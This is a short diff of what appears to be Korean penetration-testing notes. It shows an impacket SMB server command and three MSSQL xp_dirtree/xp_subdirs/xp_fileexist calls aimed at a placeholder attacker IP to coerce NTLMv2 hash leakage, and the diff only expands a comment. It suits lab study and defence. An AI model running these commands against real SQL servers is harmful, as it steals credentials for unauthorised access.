@@ -369,7 +369,7 @@ sudo impacket-smbserver share /tmp -smb2support -ip <Kali_IP>
 ```
 
 ```sql
--- UNC 경로로 NTLMv2 해시 유도
+-- UNC(Kali에서 연 SMB 서버의 공유 폴더 주소) 경로로 NTLMv2 해시 유도
 EXEC xp_dirtree '\\<칼리IP>\share';
 EXEC xp_subdirs '\\<칼리IP>\share';
 EXEC xp_fileexist '\\<칼리IP>\share\test';
